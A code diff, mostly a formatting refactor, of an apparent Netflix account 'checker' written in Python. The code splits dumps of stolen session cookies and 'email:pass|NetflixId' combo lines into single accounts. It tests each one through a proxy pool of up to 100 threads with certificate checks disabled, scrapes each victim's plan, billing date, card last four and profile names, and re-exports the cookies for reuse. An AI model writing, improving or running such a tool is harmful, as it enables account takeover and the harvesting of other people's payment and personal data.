@@ -1,6 +1,13 @@
-"""checker.py — UI-independent Netflix checker (v8.2+)."""
+"""checker.py — UI-independent Netflix checker (v8.2)."""
 
-import io, json, os, re, sqlite3, threading, time, zipfile
+import io
+import json
+import os
+import re
+import sqlite3
+import threading
+import time
+import zipfile
 from collections import defaultdict
 from concurrent.futures import ThreadPoolExecutor
 from dataclasses import dataclass, field
@@ -17,9 +24,13 @@ except ImportError:
 import requests
 from requests.adapters import HTTPAdapter
 import urllib3
+
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
-# ===== CONFIG =====
+# ============================================================
+# ==================== CONFIG ================================
+# ============================================================
+
 NETFLIX_URL = "https://www.netflix.com/account/membership"
 NFT_URL_IOS = "https://ios.prod.ftl.netflix.com/iosui/user/15.48"
 NFT_URL_ANDROID = "https://android13.prod.ftl.netflix.com/graphql"
@@ -37,8 +48,15 @@ PROXY_TEST_PARALLEL = 60
 MAX_THREADS = 100
 
 BROWSER_HEADERS = {
-    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
-    "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
+    "User-Agent": (
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
+        "AppleWebKit/537.36 (KHTML, like Gecko) "
+        "Chrome/124.0.0.0 Safari/537.36"
+    ),
+    "Accept": (
+        "text/html,application/xhtml+xml,application/xml;q=0.9,"
+        "image/avif,image/webp,*/*;q=0.8"
+    ),
     "Accept-Language": "en-US,en;q=0.9",
     "Accept-Encoding": "gzip, deflate, br",
     "Upgrade-Insecure-Requests": "1",
@@ -50,9 +68,15 @@ BROWSER_HEADERS = {
 }
 
 QUALITY_MAP = {
-    "UHD": "4K+HDR", "ULTRA_HD": "4K+HDR", "HD": "1080p",
-    "HIGH": "1080p", "MEDIUM": "720p", "SD": "480p", "LOW": "480p",
+    "UHD": "4K+HDR",
+    "ULTRA_HD": "4K+HDR",
+    "HD": "1080p",
+    "HIGH": "1080p",
+    "MEDIUM": "720p",
+    "SD": "480p",
+    "LOW": "480p",
 }
+
 PLAN_MAP = {
     "standard with ads": {"name": "Standard with Ads", "quality": "1080p", "streams": 2},
     "standard": {"name": "Standard", "quality": "1080p", "streams": 2},
@@ -60,83 +84,136 @@ PLAN_MAP = {
     "mobile": {"name": "Mobile", "quality": "480p", "streams": 1},
     "premium": {"name": "Premium", "quality": "4K+HDR", "streams": 4},
 }
+
 GQL_PLAN_ID_MAP = {
     "4000": {"name": "Mobile", "quality": "480p", "streams": 1},
     "4001": {"name": "Basic", "quality": "480p", "streams": 1},
     "4002": {"name": "Standard", "quality": "1080p", "streams": 2},
     "4003": {"name": "Premium", "quality": "4K+HDR", "streams": 4},
 }
+
 LOCALIZED_PLAN_MAP = {
-    "temel": "basic", "basico": "basic", "básico": "basic", "basique": "basic",
-    "einfach": "basic", "basis": "basic", "essenziale": "basic", "ベーシック": "basic",
-    "基础": "basic", "기본": "basic", "базовый": "basic", "أساسي": "basic",
-    "standart": "standard", "padrão": "standard", "estándar": "standard",
-    "standard mit werbung": "standard with ads", "con anuncios": "standard with ads",
-    "avec publicités": "standard with ads", "reklamlı standart": "standard with ads",
-    "스탠다드": "standard", "スタンダード": "standard", "标准": "standard",
-    "prémium": "premium", "premium plus": "premium",
+    "temel": "basic",
+    "basico": "basic",
+    "básico": "basic",
+    "basique": "basic",
+    "einfach": "basic",
+    "basis": "basic",
+    "essenziale": "basic",
+    "ベーシック": "basic",
+    "基础": "basic",
+    "기본": "basic",
+    "базовый": "basic",
+    "أساسي": "basic",
+    "standart": "standard",
+    "padrão": "standard",
+    "estándar": "standard",
+    "standard mit werbung": "standard with ads",
+    "con anuncios": "standard with ads",
+    "avec publicités": "standard with ads",
+    "reklamlı standart": "standard with ads",
+    "스탠다드": "standard",
+    "スタンダード": "standard",
+    "标准": "standard",
+    "prémium": "premium",
+    "premium plus": "premium",
 }
+
 _SESSION_KEYS = {"NetflixId", "SecureNetflixId", "nfvdid", "gsid"}
 
 COUNTRY_NAMES = {
-    'AD': 'Andorra', 'AE': 'United Arab Emirates', 'AF': 'Afghanistan', 'AG': 'Antigua and Barbuda',
-    'AI': 'Anguilla', 'AL': 'Albania', 'AM': 'Armenia', 'AO': 'Angola', 'AQ': 'Antarctica',
-    'AR': 'Argentina', 'AS': 'American Samoa', 'AT': 'Austria', 'AU': 'Australia', 'AW': 'Aruba',
-    'AX': 'Åland Islands', 'AZ': 'Azerbaijan', 'BA': 'Bosnia and Herzegovina', 'BB': 'Barbados',
-    'BD': 'Bangladesh', 'BE': 'Belgium', 'BF': 'Burkina Faso', 'BG': 'Bulgaria', 'BH': 'Bahrain',
-    'BI': 'Burundi', 'BJ': 'Benin', 'BL': 'Saint Barthélemy', 'BM': 'Bermuda', 'BN': 'Brunei',
-    'BO': 'Bolivia', 'BQ': 'Caribbean Netherlands', 'BR': 'Brazil', 'BS': 'Bahamas', 'BT': 'Bhutan',
-    'BV': 'Bouvet Island', 'BW': 'Botswana', 'BY': 'Belarus', 'BZ': 'Belize', 'CA': 'Canada',
-    'CC': 'Cocos Islands', 'CD': 'DR Congo', 'CF': 'Central African Republic', 'CG': 'Congo',
-    'CH': 'Switzerland', 'CI': "Côte d'Ivoire", 'CK': 'Cook Islands', 'CL': 'Chile', 'CM': 'Cameroon',
-    'CN': 'China', 'CO': 'Colombia', 'CR': 'Costa Rica', 'CU': 'Cuba', 'CV': 'Cabo Verde',
-    'CW': 'Curaçao', 'CX': 'Christmas Island', 'CY': 'Cyprus', 'CZ': 'Czechia', 'DE': 'Germany',
-    'DJ': 'Djibouti', 'DK': 'Denmark', 'DM': 'Dominica', 'DO': 'Dominican Republic', 'DZ': 'Algeria',
-    'EC': 'Ecuador', 'EE': 'Estonia', 'EG': 'Egypt', 'EH': 'Western Sahara', 'ER': 'Eritrea',
-    'ES': 'Spain', 'ET': 'Ethiopia', 'FI': 'Finland', 'FJ': 'Fiji', 'FK': 'Falkland Islands',
-    'FM': 'Micronesia', 'FO': 'Faroe Islands', 'FR': 'France', 'GA': 'Gabon', 'GB': 'United Kingdom',
-    'GD': 'Grenada', 'GE': 'Georgia', 'GF': 'French Guiana', 'GG': 'Guernsey', 'GH': 'Ghana',
-    'GI': 'Gibraltar', 'GL': 'Greenland', 'GM': 'Gambia', 'GN': 'Guinea', 'GP': 'Guadeloupe',
-    'GQ': 'Equatorial Guinea', 'GR': 'Greece', 'GS': 'South Georgia', 'GT': 'Guatemala', 'GU': 'Guam',
-    'GW': 'Guinea-Bissau', 'GY': 'Guyana', 'HK': 'Hong Kong', 'HM': 'Heard & McDonald Islands',
-    'HN': 'Honduras', 'HR': 'Croatia', 'HT': 'Haiti', 'HU': 'Hungary', 'ID': 'Indonesia',
-    'IE': 'Ireland', 'IL': 'Israel', 'IM': 'Isle of Man', 'IN': 'India', 'IO': 'British Indian Ocean Territory',
-    'IQ': 'Iraq', 'IR': 'Iran', 'IS': 'Iceland', 'IT': 'Italy', 'JE': 'Jersey', 'JM': 'Jamaica',
-    'JO': 'Jordan', 'JP': 'Japan', 'KE': 'Kenya', 'KG': 'Kyrgyzstan', 'KH': 'Cambodia', 'KI': 'Kiribati',
-    'KM': 'Comoros', 'KN': 'Saint Kitts and Nevis', 'KP': 'North Korea', 'KR': 'South Korea',
-    'KW': 'Kuwait', 'KY': 'Cayman Islands', 'KZ': 'Kazakhstan', 'LA': 'Laos', 'LB': 'Lebanon',
-    'LC': 'Saint Lucia', 'LI': 'Liechtenstein', 'LK': 'Sri Lanka', 'LR': 'Liberia', 'LS': 'Lesotho',
-    'LT': 'Lithuania', 'LU': 'Luxembourg', 'LV': 'Latvia', 'LY': 'Libya', 'MA': 'Morocco',
-    'MC': 'Monaco', 'MD': 'Moldova', 'ME': 'Montenegro', 'MF': 'Saint Martin', 'MG': 'Madagascar',
-    'MH': 'Marshall Islands', 'MK': 'North Macedonia', 'ML': 'Mali', 'MM': 'Myanmar', 'MN': 'Mongolia',
-    'MO': 'Macao', 'MP': 'Northern Mariana Islands', 'MQ': 'Martinique', 'MR': 'Mauritania',
-    'MS': 'Montserrat', 'MT': 'Malta', 'MU': 'Mauritius', 'MV': 'Maldives', 'MW': 'Malawi',
-    'MX': 'Mexico', 'MY': 'Malaysia', 'MZ': 'Mozambique', 'NA': 'Namibia', 'NC': 'New Caledonia',
-    'NE': 'Niger', 'NF': 'Norfolk Island', 'NG': 'Nigeria', 'NI': 'Nicaragua', 'NL': 'Netherlands',
-    'NO': 'Norway', 'NP': 'Nepal', 'NR': 'Nauru', 'NU': 'Niue', 'NZ': 'New Zealand', 'OM': 'Oman',
-    'PA': 'Panama', 'PE': 'Peru', 'PF': 'French Polynesia', 'PG': 'Papua New Guinea', 'PH': 'Philippines',
-    'PK': 'Pakistan', 'PL': 'Poland', 'PM': 'Saint Pierre and Miquelon', 'PN': 'Pitcairn Islands',
-    'PR': 'Puerto Rico', 'PS': 'Palestine', 'PT': 'Portugal', 'PW': 'Palau', 'PY': 'Paraguay',
-    'QA': 'Qatar', 'RE': 'Réunion', 'RO': 'Romania', 'RS': 'Serbia', 'RU': 'Russia', 'RW': 'Rwanda',
-    'SA': 'Saudi Arabia', 'SB': 'Solomon Islands', 'SC': 'Seychelles', 'SD': 'Sudan', 'SE': 'Sweden',
-    'SG': 'Singapore', 'SH': 'Saint Helena', 'SI': 'Slovenia', 'SJ': 'Svalbard and Jan Mayen',
-    'SK': 'Slovakia', 'SL': 'Sierra Leone', 'SM': 'San Marino', 'SN': 'Senegal', 'SO': 'Somalia',
-    'SR': 'Suriname', 'SS': 'South Sudan', 'ST': 'São Tomé and Príncipe', 'SV': 'El Salvador',
-    'SX': 'Sint Maarten', 'SY': 'Syria', 'SZ': 'Eswatini', 'TC': 'Turks and Caicos Islands',
-    'TD': 'Chad', 'TF': 'French Southern Territories', 'TG': 'Togo', 'TH': 'Thailand', 'TJ': 'Tajikistan',
-    'TK': 'Tokelau', 'TL': 'Timor-Leste', 'TM': 'Turkmenistan', 'TN': 'Tunisia', 'TO': 'Tonga',
-    'TR': 'Turkey', 'TT': 'Trinidad and Tobago', 'TV': 'Tuvalu', 'TW': 'Taiwan', 'TZ': 'Tanzania',
-    'UA': 'Ukraine', 'UG': 'Uganda', 'UM': 'U.S. Minor Outlying Islands', 'US': 'United States',
-    'UY': 'Uruguay', 'UZ': 'Uzbekistan', 'VA': 'Vatican City', 'VC': 'Saint Vincent and the Grenadines',
-    'VE': 'Venezuela', 'VG': 'British Virgin Islands', 'VI': 'U.S. Virgin Islands', 'VN': 'Vietnam',
-    'VU': 'Vanuatu', 'WF': 'Wallis and Futuna', 'WS': 'Samoa', 'YE': 'Yemen', 'YT': 'Mayotte',
-    'ZA': 'South Africa', 'ZM': 'Zambia', 'ZW': 'Zimbabwe'
+    "AD": "Andorra", "AE": "United Arab Emirates", "AF": "Afghanistan",
+    "AG": "Antigua and Barbuda", "AI": "Anguilla", "AL": "Albania",
+    "AM": "Armenia", "AO": "Angola", "AQ": "Antarctica",
+    "AR": "Argentina", "AS": "American Samoa", "AT": "Austria",
+    "AU": "Australia", "AW": "Aruba", "AX": "Åland Islands",
+    "AZ": "Azerbaijan", "BA": "Bosnia and Herzegovina", "BB": "Barbados",
+    "BD": "Bangladesh", "BE": "Belgium", "BF": "Burkina Faso",
+    "BG": "Bulgaria", "BH": "Bahrain", "BI": "Burundi", "BJ": "Benin",
+    "BL": "Saint Barthélemy", "BM": "Bermuda", "BN": "Brunei",
+    "BO": "Bolivia", "BQ": "Caribbean Netherlands", "BR": "Brazil",
+    "BS": "Bahamas", "BT": "Bhutan", "BV": "Bouvet Island",
+    "BW": "Botswana", "BY": "Belarus", "BZ": "Belize", "CA": "Canada",
+    "CC": "Cocos Islands", "CD": "DR Congo", "CF": "Central African Republic",
+    "CG": "Congo", "CH": "Switzerland", "CI": "Côte d'Ivoire",
+    "CK": "Cook Islands", "CL": "Chile", "CM": "Cameroon", "CN": "China",
+    "CO": "Colombia", "CR": "Costa Rica", "CU": "Cuba", "CV": "Cabo Verde",
+    "CW": "Curaçao", "CX": "Christmas Island", "CY": "Cyprus",
+    "CZ": "Czechia", "DE": "Germany", "DJ": "Djibouti", "DK": "Denmark",
+    "DM": "Dominica", "DO": "Dominican Republic", "DZ": "Algeria",
+    "EC": "Ecuador", "EE": "Estonia", "EG": "Egypt",
+    "EH": "Western Sahara", "ER": "Eritrea", "ES": "Spain",
+    "ET": "Ethiopia", "FI": "Finland", "FJ": "Fiji",
+    "FK": "Falkland Islands", "FM": "Micronesia", "FO": "Faroe Islands",
+    "FR": "France", "GA": "Gabon", "GB": "United Kingdom",
+    "GD": "Grenada", "GE": "Georgia", "GF": "French Guiana",
+    "GG": "Guernsey", "GH": "Ghana", "GI": "Gibraltar",
+    "GL": "Greenland", "GM": "Gambia", "GN": "Guinea",
+    "GP": "Guadeloupe", "GQ": "Equatorial Guinea", "GR": "Greece",
+    "GS": "South Georgia", "GT": "Guatemala", "GU": "Guam",
+    "GW": "Guinea-Bissau", "GY": "Guyana", "HK": "Hong Kong",
+    "HM": "Heard & McDonald Islands", "HN": "Honduras", "HR": "Croatia",
+    "HT": "Haiti", "HU": "Hungary", "ID": "Indonesia", "IE": "Ireland",
+    "IL": "Israel", "IM": "Isle of Man", "IN": "India",
+    "IO": "British Indian Ocean Territory", "IQ": "Iraq", "IR": "Iran",
+    "IS": "Iceland", "IT": "Italy", "JE": "Jersey", "JM": "Jamaica",
+    "JO": "Jordan", "JP": "Japan", "KE": "Kenya", "KG": "Kyrgyzstan",
+    "KH": "Cambodia", "KI": "Kiribati", "KM": "Comoros",
+    "KN": "Saint Kitts and Nevis", "KP": "North Korea",
+    "KR": "South Korea", "KW": "Kuwait", "KY": "Cayman Islands",
+    "KZ": "Kazakhstan", "LA": "Laos", "LB": "Lebanon",
+    "LC": "Saint Lucia", "LI": "Liechtenstein", "LK": "Sri Lanka",
+    "LR": "Liberia", "LS": "Lesotho", "LT": "Lithuania",
+    "LU": "Luxembourg", "LV": "Latvia", "LY": "Libya", "MA": "Morocco",
+    "MC": "Monaco", "MD": "Moldova", "ME": "Montenegro",
+    "MF": "Saint Martin", "MG": "Madagascar", "MH": "Marshall Islands",
+    "MK": "North Macedonia", "ML": "Mali", "MM": "Myanmar",
+    "MN": "Mongolia", "MO": "Macao", "MP": "Northern Mariana Islands",
+    "MQ": "Martinique", "MR": "Mauritania", "MS": "Montserrat",
+    "MT": "Malta", "MU": "Mauritius", "MV": "Maldives", "MW": "Malawi",
+    "MX": "Mexico", "MY": "Malaysia", "MZ": "Mozambique",
+    "NA": "Namibia", "NC": "New Caledonia", "NE": "Niger",
+    "NF": "Norfolk Island", "NG": "Nigeria", "NI": "Nicaragua",
+    "NL": "Netherlands", "NO": "Norway", "NP": "Nepal", "NR": "Nauru",
+    "NU": "Niue", "NZ": "New Zealand", "OM": "Oman", "PA": "Panama",
+    "PE": "Peru", "PF": "French Polynesia", "PG": "Papua New Guinea",
+    "PH": "Philippines", "PK": "Pakistan", "PL": "Poland",
+    "PM": "Saint Pierre and Miquelon", "PN": "Pitcairn Islands",
+    "PR": "Puerto Rico", "PS": "Palestine", "PT": "Portugal",
+    "PW": "Palau", "PY": "Paraguay", "QA": "Qatar", "RE": "Réunion",
+    "RO": "Romania", "RS": "Serbia", "RU": "Russia", "RW": "Rwanda",
+    "SA": "Saudi Arabia", "SB": "Solomon Islands", "SC": "Seychelles",
+    "SD": "Sudan", "SE": "Sweden", "SG": "Singapore",
+    "SH": "Saint Helena", "SI": "Slovenia",
+    "SJ": "Svalbard and Jan Mayen", "SK": "Slovakia",
+    "SL": "Sierra Leone", "SM": "San Marino", "SN": "Senegal",
+    "SO": "Somalia", "SR": "Suriname", "SS": "South Sudan",
+    "ST": "São Tomé and Príncipe", "SV": "El Salvador",
+    "SX": "Sint Maarten", "SY": "Syria", "SZ": "Eswatini",
+    "TC": "Turks and Caicos Islands", "TD": "Chad",
+    "TF": "French Southern Territories", "TG": "Togo",
+    "TH": "Thailand", "TJ": "Tajikistan", "TK": "Tokelau",
+    "TL": "Timor-Leste", "TM": "Turkmenistan", "TN": "Tunisia",
+    "TO": "Tonga", "TR": "Turkey", "TT": "Trinidad and Tobago",
+    "TV": "Tuvalu", "TW": "Taiwan", "TZ": "Tanzania",
+    "UA": "Ukraine", "UG": "Uganda",
+    "UM": "U.S. Minor Outlying Islands", "US": "United States",
+    "UY": "Uruguay", "UZ": "Uzbekistan", "VA": "Vatican City",
+    "VC": "Saint Vincent and the Grenadines", "VE": "Venezuela",
+    "VG": "British Virgin Islands", "VI": "U.S. Virgin Islands",
+    "VN": "Vietnam", "VU": "Vanuatu", "WF": "Wallis and Futuna",
+    "WS": "Samoa", "YE": "Yemen", "YT": "Mayotte",
+    "ZA": "South Africa", "ZM": "Zambia", "ZW": "Zimbabwe",
 }
 
 
+# ============================================================
+# ==================== DATACLASS =============================
+# ============================================================
+
 @dataclass
 class CheckResult:
-    status: str = 'ERROR'
+    status: str = "ERROR"
     msg: str = ""
     email: str = "N/A"
     owner_name: str = "N/A"
@@ -165,20 +242,27 @@ class CheckResult:
     issues: list = field(default_factory=list)
 
 
-# ===== Parsing engine =====
+# ============================================================
+# ==================== PARSING ENGINE ========================
+# ============================================================
+
 def _decode_js_hex(s: str) -> str:
-    return re.sub(r'\\x([0-9a-fA-F]{2})', lambda m: chr(int(m.group(1), 16)), s)
+    return re.sub(
+        r"\\x([0-9a-fA-F]{2})",
+        lambda m: chr(int(m.group(1), 16)),
+        s,
+    )
 
 
 def _clean_price(s: str) -> str:
     if not s:
         return s
-    if '\\u' in s or '\\U' in s:
+    if "\\u" in s or "\\U" in s:
         try:
-            s = s.encode('ascii').decode('unicode_escape')
+            s = s.encode("ascii").decode("unicode_escape")
         except Exception:
             pass
-    return s.replace('\u00a0', ' ').replace('\xa0', ' ').strip()
+    return s.replace("\u00a0", " ").replace("\xa0", " ").strip()
 
 
 def _parse_date(val) -> str:
@@ -189,27 +273,36 @@ def _parse_date(val) -> str:
         s = s.encode("raw_unicode_escape").decode("unicode_escape")
     except Exception:
         pass
-    s = s.replace("\\x20", " ").replace("\\u0020", " ").replace("&nbsp;", " ").strip()
-    if re.search(r'[A-Za-z]', s) and re.search(r'\d', s):
-        m = re.match(r'^(\d{4})-(\d{2})-(\d{2})', s)
+    s = (
+        s.replace("\\x20", " ")
+        .replace("\\u0020", " ")
+        .replace("&nbsp;", " ")
+        .strip()
+    )
+    if re.search(r"[A-Za-z]", s) and re.search(r"\d", s):
+        m = re.match(r"^(\d{4})-(\d{2})-(\d{2})", s)
         if m:
             try:
-                return datetime(int(m.group(1)), int(m.group(2)), int(m.group(3))).strftime("%B %d, %Y")
+                return datetime(
+                    int(m.group(1)), int(m.group(2)), int(m.group(3))
+                ).strftime("%B %d, %Y")
             except Exception:
                 pass
         return s
-    if re.match(r'^\d+$', s):
+    if re.match(r"^\d+$", s):
         ts = int(s)
         try:
             if ts > 9_999_999_999:
-                return datetime.utcfromtimestamp(ts / 1000).strftime("%B %d, %Y")
+                ts = ts / 1000
             return datetime.utcfromtimestamp(ts).strftime("%B %d, %Y")
         except Exception:
             pass
-    m = re.match(r'^(\d{4})-(\d{2})-(\d{2})', s)
+    m = re.match(r"^(\d{4})-(\d{2})-(\d{2})", s)
     if m:
         try:
-            return datetime(int(m.group(1)), int(m.group(2)), int(m.group(3))).strftime("%B %d, %Y")
+            return datetime(
+                int(m.group(1)), int(m.group(2)), int(m.group(3))
+            ).strftime("%B %d, %Y")
         except Exception:
             pass
     return s
@@ -223,14 +316,14 @@ def _brace_extract(html_text: str, start_pos: int):
     for i, c in enumerate(raw):
         if esc:
             esc = False
-        elif c == '\\' and in_str:
+        elif c == "\\" and in_str:
             esc = True
         elif c == '"':
             in_str = not in_str
         elif not in_str:
-            if c in '{[':
+            if c in "{[":
                 depth += 1
-            elif c in ']}':
+            elif c in "]}":
                 depth -= 1
                 if depth == 0:
                     try:
@@ -254,9 +347,15 @@ def _extract_userinfo(html_text: str) -> dict:
 
 def _extract_member_plan(html_text: str) -> dict:
     result = {}
-    m = re.search(r'"currentPlan"\s*:\s*\{[^{]*"fieldGroup"\s*:\s*"MemberPlan"\s*,\s*"fields"\s*:\s*(\{)', html_text)
+    m = re.search(
+        r'"currentPlan"\s*:\s*\{[^{]*"fieldGroup"\s*:\s*"MemberPlan"\s*,\s*"fields"\s*:\s*(\{)',
+        html_text,
+    )
     if not m:
-        m = re.search(r'"fieldGroup"\s*:\s*"MemberPlan"\s*,\s*"fields"\s*:\s*(\{)', html_text)
+        m = re.search(
+            r'"fieldGroup"\s*:\s*"MemberPlan"\s*,\s*"fields"\s*:\s*(\{)',
+            html_text,
+        )
     if not m:
         return result
     fields = _brace_extract(html_text, m.start(1))
@@ -271,10 +370,13 @@ def _extract_member_plan(html_text: str) -> dict:
     price_raw = fv(fields.get("planPrice")) or fv(fields.get("formattedPlanPrice"))
     is_on_hold = fv(fields.get("isOnHold"))
     num_extra = fv(fields.get("numExtraMembers"))
+
     if plan_name:
         result["plan_name"] = str(plan_name)
     if raw_quality:
-        result["quality"] = QUALITY_MAP.get(str(raw_quality).upper(), str(raw_quality))
+        result["quality"] = QUALITY_MAP.get(
+            str(raw_quality).upper(), str(raw_quality)
+        )
     if max_streams is not None:
         result["max_streams"] = str(max_streams)
     if has_ads is not None:
@@ -286,7 +388,9 @@ def _extract_member_plan(html_text: str) -> dict:
     if is_on_hold is not None:
         result["is_on_hold"] = bool(is_on_hold)
     if num_extra is not None:
-        result["num_extra_members"] = int(num_extra) if str(num_extra).isdigit() else 0
+        result["num_extra_members"] = (
+            int(num_extra) if str(num_extra).isdigit() else 0
+        )
     return result
 
 
@@ -316,6 +420,7 @@ def _extract_growth_account(html_text: str) -> dict:
     )
     if m:
         result["plan_id"] = m.group(1)
+
     canonical = None
     if result.get("plan_id") and result["plan_id"] in GQL_PLAN_ID_MAP:
         canonical = GQL_PLAN_ID_MAP[result["plan_id"]]
@@ -334,6 +439,7 @@ def _extract_growth_account(html_text: str) -> dict:
                     break
     if canonical:
         result["canonical_plan"] = canonical
+
     html_decoded = _decode_js_hex(html_text)
     m = re.search(
         r'"nextBillingDate"\s*:\s*\{"__typename"\s*:\s*"GrowthNextBillingDate"\s*,\s*"date"\s*:\s*"([^"]+)"',
@@ -350,9 +456,15 @@ def _extract_growth_account(html_text: str) -> dict:
 def _extract_payment_info(html_text: str) -> dict:
     result = {}
     html_decoded = _decode_js_hex(html_text)
-    m = re.search(r'"paymentMethods"\s*:\s*\{"fieldType"\s*:\s*"Custom"\s*,\s*"value"\s*:\s*(\[)', html_decoded)
+    m = re.search(
+        r'"paymentMethods"\s*:\s*\{"fieldType"\s*:\s*"Custom"\s*,\s*"value"\s*:\s*(\[)',
+        html_decoded,
+    )
     if not m:
-        m = re.search(r'"paymentMethods"\s*:\s*\{[^[]*"value"\s*:\s*(\[)', html_decoded)
+        m = re.search(
+            r'"paymentMethods"\s*:\s*\{[^[]*"value"\s*:\s*(\[)',
+            html_decoded,
+        )
     if not m:
         return result
     arr = _brace_extract(html_decoded, m.start(1))
@@ -374,6 +486,7 @@ def _extract_payment_info(html_text: str) -> dict:
         last_four = fv("cardLastFour") or fv("lastFourDigits") or fv("lastFour")
         alt_method = fv("paymentMethod")
         display_text = fv("displayText")
+
         result["is_third_party"] = bool(is_third)
         result["partner_name"] = str(partner) if partner else ""
         parts = []
@@ -399,7 +512,9 @@ def _extract_profiles_list(html_text: str):
     html_decoded = _decode_js_hex(html_text)
     names = []
     seen = set()
-    for m in re.finditer(r'"profileName"\s*:\s*"([^"]{1,60})"', html_decoded):
+    for m in re.finditer(
+        r'"profileName"\s*:\s*"([^"]{1,60})"', html_decoded
+    ):
         name = m.group(1).strip()
         if name and name not in seen:
             seen.add(name)
@@ -413,7 +528,10 @@ def _extract_profiles_list(html_text: str):
     return names, total_count
 
 
-# ===== Cookie parsing =====
+# ============================================================
+# ==================== COOKIE PARSING ========================
+# ============================================================
+
 def parse_combo_line(line: str):
     line = line.strip()
     if not line or "|" not in line or "NetflixId" not in line:
@@ -443,13 +561,21 @@ def parse_json_cookies(text: str) -> dict:
         data = json.loads(text)
         if isinstance(data, list):
             for item in data:
-                if isinstance(item, dict) and "name" in item and "value" in item:
+                if (
+                    isinstance(item, dict)
+                    and "name" in item
+                    and "value" in item
+                ):
                     cookies[item["name"]] = item["value"]
         elif isinstance(data, dict):
             inner = data.get("cookies")
             if isinstance(inner, list):
                 for item in inner:
-                    if isinstance(item, dict) and "name" in item and "value" in item:
+                    if (
+                        isinstance(item, dict)
+                        and "name" in item
+                        and "value" in item
+                    ):
                         cookies[item["name"]] = item["value"]
             elif isinstance(inner, dict):
                 cookies.update(inner)
@@ -538,24 +664,26 @@ def format_netscape_cookie(cookie_text: str) -> str:
     exp = "9999999999"
     lines = ["# Netscape HTTP Cookie File"]
     for k, v in c.items():
-        if k in _SESSION_KEYS or k in ("NetflixId", "SecureNetflixId", "nfvdid", "gsid"):
+        if k in _SESSION_KEYS or k in (
+            "NetflixId",
+            "SecureNetflixId",
+            "nfvdid",
+            "gsid",
+        ):
             lines.append(f".netflix.com\tTRUE\t/\tTRUE\t{exp}\t{k}\t{v}")
     return "\n".join(lines)
 
 
 def split_json_cookies(text: str) -> list:
-    """Split multi-account JSON exports into individual cookie strings.
-    - flat [{name,value}]      → single account, unchanged
-    - [{NetflixId: ...}, ...]  → multi-account
-    - nested [[{name,value}]]  → multi-account
-    """
     try:
         data = json.loads(text)
     except Exception:
         return [text]
     if not isinstance(data, list) or not data:
         return [text]
-    if all(isinstance(x, dict) and "name" in x and "value" in x for x in data):
+    if all(
+        isinstance(x, dict) and "name" in x and "value" in x for x in data
+    ):
         return [text]
     if all(isinstance(x, dict) for x in data):
         out = []
@@ -568,7 +696,10 @@ def split_json_cookies(text: str) -> list:
     if all(isinstance(x, list) for x in data):
         out = []
         for sub in data:
-            if all(isinstance(i, dict) and "name" in i and "value" in i for i in sub):
+            if all(
+                isinstance(i, dict) and "name" in i and "value" in i
+                for i in sub
+            ):
                 parts = [f"{i['name']}={i['value']}" for i in sub]
                 if any("NetflixId" in p or "nfvdid" in p for p in parts):
                     out.append("; ".join(parts))
@@ -578,8 +709,6 @@ def split_json_cookies(text: str) -> list:
 
 
 def _block_to_cookie_string(block: str) -> str:
-    """Convert a single cookie block (header / netscape / JSON / Email: block)
-    into a clean 'k=v; k=v' string. Returns '' if no session cookie found."""
     c = auto_parse_cookies(block)
     if not c:
         return ""
@@ -588,31 +717,31 @@ def _block_to_cookie_string(block: str) -> str:
     return format_clean_cookie(block)
 
 
-def split_cookie_blocks(text: str) -> list:
-    """Split any text / ZIP content into individual cookie strings.
-    Handles JSON arrays, Email: blocks, Netscape, combo lines, header cookies."""
+def split_cookies_from_text(text: str) -> list:
     text = (text or "").strip()
     if not text:
         return []
 
-    # 1. JSON (multi-account)
     if text.startswith(("[", "{")):
         j = split_json_cookies(text)
         if j and (len(j) > 1 or j[0] != text):
             return [x for x in j if x]
 
-    # 2. Netscape (tab separated) — treat whole block as one cookie
     if "\t" in text and parse_netscape_cookies(text):
         return [text]
 
-    # 3. Combo lines  email:pass|NetflixId=...|...
-    combos = [ln.strip() for ln in text.splitlines() if "|" in ln and "NetflixId" in ln]
+    combos = [
+        ln.strip()
+        for ln in text.splitlines()
+        if "|" in ln and "NetflixId" in ln
+    ]
     if len(combos) > 1:
         return combos
 
-    # 4. Blank-line separated blocks
     if "\n\n" in text:
-        blocks = [b.strip() for b in re.split(r'\n\s*\n+', text) if b.strip()]
+        blocks = [
+            b.strip() for b in re.split(r"\n\s*\n+", text) if b.strip()
+        ]
         if len(blocks) > 1:
             out = []
             any_cookie = False
@@ -626,63 +755,20 @@ def split_cookie_blocks(text: str) -> list:
             if any_cookie:
                 return out
 
-    # 5. One cookie per line
     lines = [l.strip() for l in text.splitlines() if l.strip()]
     if len(lines) > 1:
         ck = [l for l in lines if "NetflixId" in l or "nfvdid" in l]
         if len(ck) > 1:
             return ck
 
-    # 6. Single block
     cb = _block_to_cookie_string(text)
     return [cb if cb else text]
 
 
-def split_cookies_from_text(text: str):
-    return split_cookie_blocks(text)
+# ============================================================
+# ==================== PROXY POOL ============================
+# ============================================================
 
-
-def extract_all_cookies_from_text(text: str) -> list:
-    """JSON-aware top-level entry point used by the bot."""
-    text = (text or "").strip()
-    if not text:
-        return []
-    try:
-        j = split_json_cookies(text)
-        if j and len(j) > 1:
-            return [x for x in j if x]
-    except Exception:
-        pass
-    return split_cookie_blocks(text)
-
-
-# ===== Proxy text helpers =====
-def is_proxy_list_text(text: str) -> bool:
-    text = (text or "").strip()
-    if not text:
-        return False
-    low = text.lower()
-    if "netflixid" in low or "nfvdid" in low:
-        return False
-    lines = [l.strip() for l in text.splitlines() if l.strip()]
-    if not lines:
-        return False
-    good = sum(1 for l in lines if parse_proxy(l))
-    return good >= max(1, int(len(lines) * 0.6))
-
-
-def parse_proxies_from_text(text: str) -> list:
-    out, seen = [], set()
-    for line in (text or "").splitlines():
-        for part in line.replace(",", " ").split():
-            p = part.strip()
-            if p and p not in seen and parse_proxy(p):
-                seen.add(p)
-                out.append(p)
-    return out
-
-
-# ===== Proxy pool =====
 def parse_proxy(p: str):
     p = (p or "").strip()
     if not p:
@@ -711,7 +797,9 @@ def check_proxy(proxy_str: str):
             t0 = time.time()
             sess = requests.Session()
             sess.trust_env = False
-            r = sess.get(url, proxies=proxy, timeout=PROXY_TIMEOUT, verify=False)
+            r = sess.get(
